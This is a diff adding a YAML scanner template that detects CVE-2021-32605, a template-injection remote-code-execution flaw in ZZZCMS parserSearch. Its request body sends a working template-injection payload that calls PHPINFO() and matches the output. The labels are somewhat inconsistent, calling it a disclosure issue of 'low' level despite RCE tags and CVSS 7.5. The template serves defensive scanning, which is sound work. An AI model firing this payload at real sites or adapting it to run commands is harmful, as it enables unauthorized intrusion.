@@ -1,0 +1,73 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2430
+CVEId: CVE-2021-32605
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: low
+RequestConfigs:
+  - Method: POST
+    Url: /?location=search
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: keys={if:=PHPINFO()}{end if}
+    AdditionalParams: ""
+    Remark: 探测请求：触发 phpinfo 输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      PHP Version
+      phpinfo()
+      Configuration File (php.ini) Path
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - rce
+  - ssti
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ZZZCMS parserSearch 远程命令执行漏洞
+    Description: |-
+      ZZZCMS parserSearch 存在模板注入导致远程命令执行漏洞 参考链接： + https://srcincite.io/advisories/src-2021-0015/ + https://nvd.nist.gov/vuln/detail/CVE-2021-32605
+      触发 phpinfo 输出，响应命中 PHP Version / phpinfo() 等特征即判定；只读探测。
+      phpinfo 被禁用（disable_functions）时漏报。
+    Solution: 删除或下线 phpinfo 调试入口；生产环境禁用调试函数；升级官方修复版本。
+    AffectedProducts: plain app="zzzcms"
+  en:
+    Name: ZZZCMS phpinfo Disclosure
+    Description: |-
+      Triggers phpinfo output; PHP Version / phpinfo() signatures in the response confirm it. Read-only.
+      Misses when phpinfo is disabled via disable_functions.
+    Solution: Remove phpinfo debug entry points; disable debug functions in production; upgrade to the official fixed version.
+    AffectedProducts: ZZZCMS
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2021-32605
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
